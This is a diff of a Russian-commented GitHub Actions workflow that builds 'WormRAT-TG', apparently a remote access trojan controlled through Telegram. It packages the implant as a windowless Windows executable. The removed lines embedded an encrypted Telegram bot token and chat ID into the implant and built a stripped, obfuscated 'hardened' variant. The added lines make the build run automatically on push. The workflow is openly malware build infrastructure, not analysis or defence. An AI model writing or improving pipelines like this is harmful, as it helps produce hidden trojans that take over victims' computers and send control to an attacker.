@@ -1,19 +1,12 @@
 name: build-wormrat-tg
 
 on:
+  push:
+    branches: [ main, master ]
   workflow_dispatch:
-    inputs:
-      tg_token:
-        description: 'Токен Telegram-бота'
-        required: true
-        type: string
-      tg_chat:
-        description: 'Chat ID получателя'
-        required: true
-        type: string
 
 jobs:
-  build-pyinstaller:
+  build:
     runs-on: windows-latest
     steps:
       - uses: actions/checkout@v4
@@ -29,16 +22,9 @@ jobs:
           pip install -r implant/requirements.txt
           pip install pyinstaller
 
-      - name: Шифрование настроек
-        env:
-          WORM_TG_TOKEN: ${{ github.event.inputs.tg_token }}
-          WORM_TG_CHAT: ${{ github.event.inputs.tg_chat }}
-        run: |
-          python -c "import os; os.makedirs('build_tmp', exist_ok=True); from build import зашифровать; data=open('implant/implant.py',encoding='utf-8').read(); data=data.replace('ВСТАВЬ_TOKEN_B64', зашифровать(os.environ['WORM_TG_TOKEN'])).replace('ВСТАВЬ_CHAT_B64', зашифровать(os.environ['WORM_TG_CHAT'])); open('build_tmp/implant_enc.py','w',encoding='utf-8').write(data)"
-
       - name: Сборка exe (PyInstaller)
         run: |
-          pyinstaller --onefile --noconsole --name WormRAT-TG --distpath dist --workpath build_pyi --specpath build_pyi build_tmp/implant_enc.py
+          python build.py
 
       - name: Подготовка артефактов
         run: |
@@ -49,40 +35,3 @@ jobs:
         with:
           name: WormRAT-TG-win64
           path: out/WormRAT-TG.exe
-
-  build-pyinstaller-hardened:
-    runs-on: windows-latest
-    steps:
-      - uses: actions/checkout@v4
-
-      - uses: actions/setup-python@v5
-        with:
-          python-version: '3.11'
-          architecture: 'x64'
-
-      - name: Установка зависимостей
-        run: |
-          python -m pip install --upgrade pip
-          pip install -r implant/requirements.txt
-          pip install pyinstaller
-
-      - name: Шифрование настроек
-        env:
-          WORM_TG_TOKEN: ${{ github.event.inputs.tg_token }}
-          WORM_TG_CHAT: ${{ github.event.inputs.tg_chat }}
-        run: |
-          python -c "import os; os.makedirs('build_tmp', exist_ok=True); from build import зашифровать; data=open('implant/implant.py',encoding='utf-8').read(); data=data.replace('ВСТАВЬ_TOKEN_B64', зашифровать(os.environ['WORM_TG_TOKEN'])).replace('ВСТАВЬ_CHAT_B64', зашифровать(os.environ['WORM_TG_CHAT'])); open('build_tmp/implant_enc.py','w',encoding='utf-8').write(data)"
-
-      - name: Сборка exe (PyInstaller, stripped)
-        run: |
-          pyinstaller --onefile --noconsole --name WormRAT-TG-Obf --distpath dist_hard --workpath build_pyi_hard --specpath build_pyi_hard --strip --upx-dir= build_tmp/implant_enc.py
-
-      - name: Подготовка артефактов
-        run: |
-          mkdir out_hard
-          copy dist_hard\WormRAT-TG-Obf.exe out_hard\WormRAT-TG-Obf.exe
-
-      - uses: actions/upload-artifact@v4
-        with:
-          name: WormRAT-TG-win64-hardened
-          path: out_hard/WormRAT-TG-Obf.exe
